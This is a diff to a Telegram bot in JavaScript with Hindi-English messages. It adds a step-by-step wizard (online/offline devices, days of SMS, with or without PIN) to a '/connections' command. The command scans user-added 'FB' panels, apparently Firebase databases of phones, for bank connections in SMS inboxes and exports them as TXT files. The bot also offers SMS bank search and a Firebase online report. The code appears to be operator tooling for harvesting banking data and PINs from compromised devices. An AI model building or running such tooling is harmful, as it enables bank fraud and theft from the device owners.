@@ -45,12 +45,23 @@ import {
   runBankConnectionsScan,
   buildConnectionsSummary,
   buildConnectionsKeyboard,
+  buildConnectionsFullTxt,
   buildConnectionsTxt,
   filterConnectionsByBank,
   filterConnectionsByDays,
   buildDaysKeyboard,
   dayLabel,
 } from './lib/bankConnections.mjs';
+import {
+  bankWizardMessage,
+  bankStatusKeyboard,
+  bankDaysKeyboard,
+  bankPinKeyboard,
+  bankStartKeyboard,
+  editBankWizardStep,
+  optsFromBankWizard,
+  defaultBankConnectOpts,
+} from './lib/bankConnectWizard.mjs';
 import { downloadDocumentText } from './lib/telegramFile.mjs';
 
 const TOKEN = process.env.TELEGRAM_BOT_TOKEN;
@@ -61,6 +72,7 @@ const SEARCH_WIZARD = new Map();
 const BANK_CONN_CACHE = new Map();
 const BANK_CONN_RUN = new Map();
 const BANK_FORCE_STOP = new Map();
+const BANK_CONN_WIZARD = new Map();
 const BANK_CONN_TTL_MS = 3 * 60 * 60 * 1000;
 
 if (!TOKEN) {
@@ -484,7 +496,7 @@ bot.action(/^sw\|go\|start$/, async ctx => {
 bot.command(['scan', 'find'], ctx => {
   ctx.reply(
     'Use:\n🔎 `/search` — SMS bank search\n' +
-      '🏦 `/bankconnect` — bank buttons + TXT export\n' +
+      '🏦 `/connections` — wizard: online/offline · days · PIN · TXT\n' +
       '🔥 `/fbscan` — Firebase online report',
     { parse_mode: 'Markdown' }
   );
@@ -505,16 +517,22 @@ function bankCacheFor(userId) {
   return c;
 }
 
-async function sendBankTxt(ctx, records, title, fnamePrefix) {
-  const body = buildConnectionsTxt(records, title);
+async function sendBankTxt(ctx, records, title, fnamePrefix, { scan, filterOpts } = {}) {
+  const body = buildConnectionsTxt(records, title, scan, filterOpts);
   await ctx.replyWithDocument(
     Input.fromBuffer(Buffer.from(body, 'utf8'), `${fnamePrefix}_${Date.now()}.txt`)
   );
 }
 
-async function deliverBankConnect(ctx, statusMsgId, out, panels, partial = false) {
+async function deliverBankConnect(ctx, statusMsgId, out, panels, partial = false, filterOpts = null) {
   const userId = uid(ctx);
-  const payload = { ...out, panelsCount: panels.length, at: Date.now() };
+  const exportOpts = filterOpts || out.scanOpts || defaultBankConnectOpts();
+  const payload = {
+    ...out,
+    panelsCount: panels.length,
+    scanOpts: exportOpts,
+    at: Date.now(),
+  };
   BANK_CONN_CACHE.set(userId, payload);
   let summary = buildConnectionsSummary(out, `TXT · ${panels.length} FB`).slice(0, 3900);
   if (partial) summary = `⚠️ Partial scan — jo mila wahi:\n\n${summary}`;
@@ -532,11 +550,9 @@ async function deliverBankConnect(ctx, statusMsgId, out, panels, partial = false
   }
 
   if (out.connections.length) {
-    await sendBankTxt(
-      ctx,
-      out.connections,
-      `All Banks — Total ${out.connections.length} links`,
-      'connections_all'
+    const body = buildConnectionsFullTxt(out, exportOpts, `TXT · ${panels.length} FB`);
+    await ctx.replyWithDocument(
+      Input.fromBuffer(Buffer.from(body, 'utf8'), `connections_all_${Date.now()}.txt`)
     );
   }
   await ctx.reply(summary, keyboard);
@@ -545,7 +561,24 @@ async function deliverBankConnect(ctx, statusMsgId, out, panels, partial = false
   }
 }
 
-async function executeBankConnect(ctx) {
+function startBankConnectWizard(ctx) {
+  const panels = getPanels(uid(ctx));
+  if (!panels.length) {
+    return ctx.reply('Pehle `addtxt` se *apna* panels add karo.', { parse_mode: 'Markdown' });
+  }
+  BANK_CONN_WIZARD.set(uid(ctx), {
+    status: null,
+    days: null,
+    pin: null,
+    panelsCount: panels.length,
+  });
+  return ctx.reply(bankWizardMessage({ panelsCount: panels.length }, 1), {
+    parse_mode: 'Markdown',
+    ...bankStatusKeyboard(),
+  });
+}
+
+async function executeBankConnect(ctx, scanOpts = defaultBankConnectOpts()) {
   const userId = uid(ctx);
   const panels = getPanels(userId);
   if (!panels.length) {
@@ -557,11 +590,19 @@ async function executeBankConnect(ctx) {
   const slot = tryStartJob(userId, 'bankconnect');
   if (!slot.ok) return slotBusyReply(ctx, slot);
   SEARCH_ABORT.set(userId, 'running');
+  BANK_CONN_WIZARD.delete(userId);
+  const statusLbl = scanOpts.bothStatus
+    ? 'Both'
+    : scanOpts.offline
+      ? 'Offline'
+      : 'Online';
+  const pinLbl = scanOpts.pinBoth ? 'PIN mix' : scanOpts.pinOnly ? 'With PIN' : 'Without PIN';
+  const dayLbl = scanOpts.days === 0 ? 'All time' : `${scanOpts.days}d SMS`;
   const status = await ctx.reply(
     `🏦 Bank connect — *${panels.length}* FB\n` +
-      `⚡ Fast mode: har panel max *10* online · khali inbox par backup restore\n` +
-      `~${Math.max(5, Math.ceil(panels.length / 350))} min · last 20 FB slow ho sakte\n` +
-      '`/done` = ruko + jo links mile buttons + TXT',
+      `🎛 ${statusLbl} · ${dayLbl} · ${pinLbl}\n` +
+      `⚡ Max *10* device/panel · khali inbox → backup restore\n` +
+      '`/done` = ruko + TXT + buttons',
     { parse_mode: 'Markdown' }
   );
   BANK_CONN_RUN.set(userId, { statusMsgId: status.message_id, panels: panels.length });
@@ -599,6 +640,7 @@ async function executeBankConnect(ctx) {
       },
       {
         panelParallel,
+        scanOpts,
         shouldAbort: () =>
           BANK_FORCE_STOP.get(userId) || SEARCH_ABORT.get(userId) !== 'running',
         onSnapshot: snap => {
@@ -614,28 +656,82 @@ async function executeBankConnect(ctx) {
     if (partial && !out.connections.length) {
       const cached = bankCacheFor(userId);
       if (cached?.connections?.length) {
-        await deliverBankConnect(ctx, status.message_id, cached, panels, true);
+        await deliverBankConnect(ctx, status.message_id, cached, panels, true, scanOpts);
         return;
       }
     }
-    await deliverBankConnect(ctx, status.message_id, out, panels, partial);
+    const deliverOut = { ...out, scanOpts };
+    await deliverBankConnect(ctx, status.message_id, deliverOut, panels, partial, scanOpts);
   } catch (e) {
     await ctx.telegram
       .editMessageText(ctx.chat.id, status.message_id, undefined, '❌ ' + e.message)
       .catch(() => {});
     const cached = bankCacheFor(userId);
     if (cached?.connections?.length) {
-      await deliverBankConnect(ctx, status.message_id, cached, panels, true).catch(() => {});
+      await deliverBankConnect(ctx, status.message_id, cached, panels, true, scanOpts).catch(
+        () => {}
+      );
     }
   } finally {
     SEARCH_ABORT.delete(userId);
     BANK_CONN_RUN.delete(userId);
+    BANK_FORCE_STOP.delete(userId);
     endJob(userId);
   }
 }
 
 bot.command(['bankconnect', 'connections', 'freshconnect'], ctx => {
-  runDetached(executeBankConnect(ctx), 'bankconnect');
+  const text = ctx.message.text.trim();
+  if (/\bnow\b/i.test(text)) {
+    runDetached(executeBankConnect(ctx, defaultBankConnectOpts()), 'bankconnect');
+    return;
+  }
+  startBankConnectWizard(ctx);
+});
+
+bot.action(/^bw\|st\|(online|offline|both)$/, async ctx => {
+  await ctx.answerCbQuery();
+  const w = BANK_CONN_WIZARD.get(uid(ctx));
+  if (!w) return ctx.answerCbQuery('Pehle /connections bhejo', { show_alert: true });
+  w.status = ctx.match[1];
+  BANK_CONN_WIZARD.set(uid(ctx), w);
+  await editBankWizardStep(ctx, w, 2, bankDaysKeyboard);
+});
+
+bot.action(/^bw\|day\|(\d+)$/, async ctx => {
+  await ctx.answerCbQuery();
+  const w = BANK_CONN_WIZARD.get(uid(ctx));
+  if (!w?.status) return ctx.answerCbQuery('Step 1 pehle', { show_alert: true });
+  w.days = parseInt(ctx.match[1], 10);
+  BANK_CONN_WIZARD.set(uid(ctx), w);
+  await editBankWizardStep(ctx, w, 3, bankPinKeyboard);
+});
+
+bot.action(/^bw\|pin\|(with|without|both)$/, async ctx => {
+  await ctx.answerCbQuery();
+  const w = BANK_CONN_WIZARD.get(uid(ctx));
+  if (!w?.status || w.days === null || w.days === undefined) {
+    return ctx.answerCbQuery('Days choose karo', { show_alert: true });
+  }
+  w.pin = ctx.match[1];
+  BANK_CONN_WIZARD.set(uid(ctx), w);
+  await editBankWizardStep(ctx, w, 4, bankStartKeyboard);
+});
+
+bot.action(/^bw\|go\|start$/, async ctx => {
+  await ctx.answerCbQuery('Scan start...');
+  const w = BANK_CONN_WIZARD.get(uid(ctx));
+  if (!w?.status || w.days === null || w.days === undefined || !w.pin) {
+    return ctx.answerCbQuery('Status → Days → PIN complete karo', { show_alert: true });
+  }
+  const scanOpts = optsFromBankWizard(w);
+  try {
+    await ctx.editMessageText(
+      bankWizardMessage(w, 4) + '\n\n⚡ *Scan start* — bank connections...',
+      { parse_mode: 'Markdown' }
+    );
+  } catch (_) {}
+  runDetached(executeBankConnect(ctx, scanOpts), 'bankconnect');
 });
 
 bot.action(/^bc\|all$/, async ctx => {
@@ -645,7 +741,10 @@ bot.action(/^bc\|all$/, async ctx => {
     return;
   }
   await ctx.answerCbQuery('All banks TXT');
-  await sendBankTxt(ctx, cache.connections, `All Banks (${cache.connections.length})`, 'connections_all');
+  await sendBankTxt(ctx, cache.connections, `All Banks (${cache.connections.length})`, 'connections_all', {
+    scan: cache,
+    filterOpts: cache.scanOpts,
+  });
 });
 
 bot.action(/^bc\|i\|(\d+)$/, async ctx => {
@@ -663,7 +762,10 @@ bot.action(/^bc\|i\|(\d+)$/, async ctx => {
   const subset = filterConnectionsByBank(cache.connections, bank);
   await ctx.answerCbQuery(`${bank} · ${subset.length}`);
   const safe = bank.replace(/[^\w]+/g, '_').slice(0, 24);
-  await sendBankTxt(ctx, subset, `${bank} (${subset.length})`, `bank_${safe}`);
+  await sendBankTxt(ctx, subset, `${bank} (${subset.length})`, `bank_${safe}`, {
+    scan: cache,
+    filterOpts: cache.scanOpts,
+  });
 });
 
 bot.action(/^bc\|d\|(all|i,\d+)\|(\d+)$/, async ctx => {
@@ -707,7 +809,9 @@ bot.command('done', async ctx => {
   const wasRunning = SEARCH_ABORT.get(userId) === 'running';
   SEARCH_ABORT.delete(userId);
   SEARCH_WIZARD.delete(userId);
+  BANK_CONN_WIZARD.delete(userId);
 
+  BANK_FORCE_STOP.set(userId, true);
   if (wasRunning && kind === 'bankconnect') {
     const cached = bankCacheFor(userId);
     const run = BANK_CONN_RUN.get(userId);
